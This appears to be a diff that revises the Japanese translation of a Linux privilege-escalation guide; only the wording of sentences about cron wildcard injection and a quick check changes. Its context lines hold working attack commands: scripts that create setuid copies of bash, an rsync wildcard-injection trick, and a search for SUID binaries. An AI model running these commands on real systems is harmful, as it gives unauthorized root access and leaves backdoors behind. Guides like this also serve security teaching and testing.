@@ -540,13 +540,13 @@ echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/overwrite.sh
 
 ### <span class="translation-source-anchor" id="cron-using-a-script-with-a-wildcard-wildcard-injection"></span>ワイルドカードを含むスクリプトを Cron で実行する（ワイルドカードインジェクション）
 
-root が実行するスクリプト内のコマンドに「**\***」が含まれている場合、これを悪用して予期しないこと（権限昇格など）を実行できる可能性があります。例:
+root がスクリプトを実行し、そのコマンド内に「\*」が含まれている場合、これを悪用して予期しない動作（権限昇格など）を引き起こせる可能性があります。例：
 
 ```bash
 rsync -a *.sh rsync://host.back/src/rbd #You can create a file called "-e sh myscript.sh" so the script will execute our script
 ```
 
-**ワイルドカードの前に次のようなパスが付いている場合** _**/some/path/\***_ **の場合は脆弱ではありません（** _**./\***_ **の場合も同様です）。**
+**ワイルドカードの前に次のようなパスが付いていれば** _**/some/path/\***_ **、脆弱ではありません（** _./\*_ **の場合も同様です）。**
 
 ワイルドカードを悪用するその他の手法については、次のページを参照してください:
 
@@ -1514,7 +1514,7 @@ echo 'cp /bin/bash /var/tmp/rootbash; chmod 4755 /var/tmp/rootbash' >> /usr/loca
 /var/tmp/rootbash -p
 ```
 
-簡単な確認：
+簡単な確認方法：
 
 ```bash
 find / -perm -4000 -type f 2>/dev/null
